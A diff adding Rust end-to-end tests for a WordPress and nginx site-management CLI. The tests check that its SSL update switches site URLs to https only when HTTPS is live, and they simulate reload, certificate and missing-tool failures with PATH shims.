+        if !x67_may_run(TEST, false) || !e2e_image_or_skip(TEST, "moves the WP-CLI phar") {
+            return;
+        }
+        let mut cleanup = urls_installed_http_site("urls-nowpcli.e2sp.test");
+        let domain = cleanup.site.0;
+        let (http, https) = (format!("http://{domain}"), format!("https://{domain}"));
+        let rerun = format!("sudo e2sp update {domain} --ssl");
+
+        let hidden = HiddenWpCli::hide();
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 0);
+        assert!(stdout.contains("updated successfully"), "{stdout}");
+        assert!(stderr.contains("WordPress URLs not checked"), "{stderr}");
+        assert!(stderr.contains(&rerun), "{stderr}");
+        assert_ssl_installed(&cleanup.site);
+        // Still unknown on a re-run: refused, naming only that cause.
+        for flags in [&["--ssl"][..], &["--ssl", "--php", "8.5"]] {
+            let (_, stderr) = urls_update(&mut cleanup, flags, 1);
+            assert!(stderr.contains("✗ WordPress URLs not checked"), "{stderr}");
+            assert_eq!(stderr.matches("not checked").count(), 1, "{stderr}");
+            assert!(!stderr.contains("SSL seems to already exist"), "{stderr}");
+            assert!(!stderr.contains("/etc/nginx/ssl"), "{stderr}");
+        }
+        drop(hidden);
+
+        assert_eq!(urls_of(&cleanup.site), (http.clone(), http));
+        urls_update(&mut cleanup, &["--ssl"], 0);
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), https));
+    }
+
+    /// A multisite and a WordPress that does not load: SSL succeeds with a
+    /// warning and no URL is touched.
+    #[test]
+    #[ignore]
+    fn test_urls_multisite_and_broken_site_only_warn_as_root() {
+        let _root = root_test_lock();
+        if !x67_may_run(
+            "test_urls_multisite_and_broken_site_only_warn_as_root",
+            false,
+        ) {
+            return;
+        }
+        let mut multi = urls_installed_http_site("urls-multi.e2sp.test");
+        urls_wp(&multi.site, &["core", "multisite-convert"]);
+        let before = urls_of(&multi.site);
+        let (_, stderr) = urls_update(&mut multi, &["--ssl"], 0);
+        assert!(stderr.contains("WordPress multisite"), "{stderr}");
+        assert_ssl_installed(&multi.site);
+        assert_eq!(urls_of(&multi.site), before);
+
+        let mut broken = urls_installed_http_site("urls-broken.e2sp.test");
+        urls_add_to_wp_config(&broken.site, "exit( \"\\x1b[2Jgone\" );");
+        let (_, stderr) = urls_update(&mut broken, &["--ssl"], 0);
+        assert!(stderr.contains('⚠'), "{stderr}");
+        assert!(!stderr.contains("\u{1b}[2J"), "{stderr:?}");
+        assert_ssl_installed(&broken.site);
+    }
+
+    /// The final reload fails after the HTTPS block was written: the URLs
+    /// stay on http (HTTPS is not live). The re-run reloads, then switches;
+    /// combined with `--php` it also moves the site.
+    #[test]
+    #[ignore]
+    fn test_urls_wait_for_a_successful_reload_as_root() {
+        let _root = root_test_lock();
+        const TEST: &str = "test_urls_wait_for_a_successful_reload_as_root";
+        if !x67_may_run(TEST, false) || !e2e_image_or_skip(TEST, "wraps nginx, needs PHP 8.3") {
+            return;
+        }
+        let mut cleanup = urls_installed_http_site("urls-reload.e2sp.test");
+        let domain = cleanup.site.0;
+        let (http, https) = (format!("http://{domain}"), format!("https://{domain}"));
+
+        // The wrapper lets acme.sh's own reload (the first) through and fails
+        // e2sp's.
+        let (_shim, path) = urls_path_shim(
+            "nginx",
+            "marker=$(dirname \"$0\")/reloaded\nif [ \"$1\" = -s ]; then\n  [ -e \"$marker\" ] && { echo refused >&2; exit 1; }\n  touch \"$marker\"\nfi\nexec /usr/sbin/nginx \"$@\"",
+        );
+        let out = cmd!()
+            .args(["update", domain, "--ssl"])
+            .env("PATH", path)
+            .output()
+            .unwrap();
+        let stderr = String::from_utf8_lossy(&out.stderr);
+        assert_eq!(out.status.code(), Some(1), "{stderr}");
+        assert!(stderr.contains("Failed to reload Nginx"), "{stderr}");
+        assert!(
+            stderr.contains(&format!(
+                "once Nginx is reloaded: sudo e2sp update {domain} --ssl"
+            )),
+            "{stderr}"
+        );
+        assert_eq!(urls_of(&cleanup.site), (http.clone(), http));
+
+        let (stdout, _) = urls_update(&mut cleanup, &["--ssl", "--php", "8.3"], 0);
+        assert!(stdout.contains("Nginx reloaded successfully"), "{stdout}");
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), https));
+        let conf = std::fs::read_to_string(cleanup.site.conf()).unwrap();
+        assert_eq!(conf.matches("php8.3-fpm.sock").count(), 2, "{conf}");
+        https_get(&cleanup.site, 200);
+    }
+
+    /// A directory with an executable `name` (shell `script`) and a `PATH`
+    /// that finds it first.
+    fn urls_path_shim(name: &str, script: &str) -> (tempfile::TempDir, String) {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = tempfile::TempDir::new().unwrap();
+        let file = dir.path().join(name);
+        std::fs::write(&file, format!("#!/bin/sh\n{script}\n")).unwrap();
+        std::fs::set_permissions(&file, std::fs::Permissions::from_mode(0o755)).unwrap();
+        let path = format!(
+            "{}:{}",
+            dir.path().display(),
+            std::env::var("PATH").unwrap()
+        );
+        (dir, path)
+    }
+
+    /// An expired certificate is not live HTTPS on any path (first-time,
+    /// no-op, resumed switch, `--setup`): exit 1, the renewal command, URLs
+    /// untouched. With a valid certificate the printed re-run finishes.
+    #[test]
+    #[ignore]
+    fn test_urls_expired_certificate_never_switches_as_root() {
+        let _root = root_test_lock();
+        const TEST: &str = "test_urls_expired_certificate_never_switches_as_root";
+        if !x67_may_run(TEST, false) || !e2e_image_or_skip(TEST, "needs OpenSSL 3.4") {
+            return;
+        }
+        let mut cleanup = urls_installed_http_site("urls-expired.e2sp.test");
+        let domain = cleanup.site.0;
+        let (http, https) = (format!("http://{domain}"), format!("https://{domain}"));
+        let renew = format!("acme.sh --renew -d {domain} --force");
+        let assert_refused = |stderr: &str| {
+            assert!(stderr.contains("has expired"), "{stderr}");
+            assert!(stderr.contains(&renew), "{stderr}");
+            assert!(!stderr.contains("SSL seems to already exist"), "{stderr}");
+            assert!(!stderr.contains("does not answer"), "{stderr}");
+        };
+
+        // First-time: a fresh certificate is only ever expired by a wrong
+        // clock, so openssl's answer is faked.
+        let (_shim, path) = urls_path_shim(
+            "openssl",
+            "[ \"$1 $2 $3\" = 'x509 -checkend 0' ] && exit 1\nexec /usr/bin/openssl \"$@\"",
+        );
+        let out = cmd!()
+            .args(["update", domain, "--ssl"])
+            .env("PATH", path)
+            .output()
+            .unwrap();
+        assert_eq!(out.status.code(), Some(1), "{out:?}");
+        assert_refused(&String::from_utf8_lossy(&out.stderr));
+        assert_ssl_installed(&cleanup.site);
+        assert_eq!(urls_of(&cleanup.site), (http.clone(), http.clone()));
+
+        const EXPIRED: [&str; 4] = [
+            "-not_before",
+            "20200101000000Z",
+            "-not_after",
+            "20210101000000Z",
+        ];
+        // Resumed switch (both URLs are still on http).
+        install_certificate(&cleanup.site, &EXPIRED);
+        let (_, stderr) = urls_update(&mut cleanup, &["--ssl"], 1);
+        assert_refused(&stderr);
+        assert_eq!(urls_of(&cleanup.site), (http.clone(), http));
+
+        install_certificate(&cleanup.site, &["-days", "30"]);
+        urls_update(&mut cleanup, &["--ssl"], 0);
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), https.clone()));
+
+        // Nothing left to switch: not a no-op either.
+        install_certificate(&cleanup.site, &EXPIRED);
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 1);
+        assert_refused(&stderr);
+        assert!(!stdout.contains("already enabled"), "{stdout}");
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), https));
+    }
+
+    /// Without `openssl` the message says so instead of blaming nginx. The
+    /// `PATH` holds only what e2sp needs besides it.
+    #[test]
+    #[ignore]
+    fn test_urls_missing_openssl_is_not_blamed_on_nginx_as_root() {
+        let _root = root_test_lock();
+        const TEST: &str = "test_urls_missing_openssl_is_not_blamed_on_nginx_as_root";
+        if !x67_may_run(TEST, false) || !e2e_image_or_skip(TEST, "knows the tools' paths") {
+            return;
+        }
+        let mut stat = x67_guard("urls-noopenssl.e2sp.test");
+        let domain = stat.site.0;
+        x67_ok(&mut stat, &["spawn", domain, "--no-wp", "--ssl"]);
+        let bin = tempfile::TempDir::new().unwrap();
+        for tool in ["/usr/sbin/nginx", "/usr/local/bin/acme.sh"] {
+            let name = std::path::Path::new(tool).file_name().unwrap();
+            std::os::unix::fs::symlink(tool, bin.path().join(name)).unwrap();
+        }
+        let out = cmd!()
+            .args(["update", domain, "--ssl"])
+            .env("PATH", bin.path())
+            .output()
+            .unwrap();
+        let stderr = String::from_utf8_lossy(&out.stderr);
+        assert_eq!(out.status.code(), Some(1), "{stderr}");
+        assert!(stderr.contains("openssl did not run"), "{stderr}");
+        assert!(!stderr.contains("does not answer"), "{stderr}");
+    }
+
+    /// `update --setup` with e2sp's HTTPS block commented out: WordPress is
+    /// installed with `http` URLs that work, and a warning says why and how to
+    /// get `https`; doing that works.
+    #[test]
+    #[ignore]
+    fn test_urls_setup_with_disabled_https_block_uses_http_as_root() {
+        let _root = root_test_lock();
+        const TEST: &str = "test_urls_setup_with_disabled_https_block_uses_http_as_root";
+        if !x67_may_run(TEST, false) {
+            return;
+        }
+        let mut cleanup = x67_guard("urls-setup-off.e2sp.test");
+        let domain = cleanup.site.0;
+        let (http, https) = (format!("http://{domain}"), format!("https://{domain}"));
+        x67_ok(&mut cleanup, &["spawn", domain, "--ssl"]);
+        let enabled = std::fs::read_to_string(cleanup.site.conf()).unwrap();
+        disable_https_block(&cleanup.site);
+
+        let (_, stderr) = urls_update(&mut cleanup, &["--setup"], 0);
+        assert!(
+            stderr.contains(&format!("⚠ WordPress will use {http}")),
+            "{stderr}"
+        );
+        assert_eq!(urls_of(&cleanup.site), (http.clone(), http));
+        let (_, login) = http_get(domain, "/wp-login.php");
+        assert!(login.contains("loginform"), "{login}");
+
+        std::fs::write(cleanup.site.conf(), enabled).unwrap();
+        reload_nginx_checked();
+        urls_update(&mut cleanup, &["--ssl"], 0);
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), https));
+    }
+
+    // ===== END update --ssl on an installed WordPress =====
 
     // ===== Helper Functions =====
 
@@ -3873,7 +4731,7 @@ x67_license = "X67-LICENSE-VALUE-123"
     impl Drop for DropDbOnDrop {
         /// `DROP DATABASE IF EXISTS`, reported on failure.
         fn drop(&mut self) {
-            if !mariadb_exec(&format!("DROP DATABASE IF EXISTS `{}`", self.0)) {
+            if !sql_exec(&format!("DROP DATABASE IF EXISTS `{}`", self.0)) {
                 eprintln!("cleanup failed: drop database {} manually", self.0);
             }
         }
@@ -4012,7 +4870,7 @@ x67_license = "X67-LICENSE-VALUE-123"
         fixed.spawn(&["--no-wp"]);
         wp.spawn(&["--no-wp"]);
         let _db_guard = DropDbOnDrop(db.clone());
-        assert!(mariadb_exec(&format!(
+        assert!(sql_exec(&format!(
             "CREATE DATABASE `{db}`; CREATE TABLE `{db}`.`wp_options` (id INT)"
         )));
         std::fs::write(format!("{}/wp-config.php", wp.site.root()), "<?php\n").unwrap();
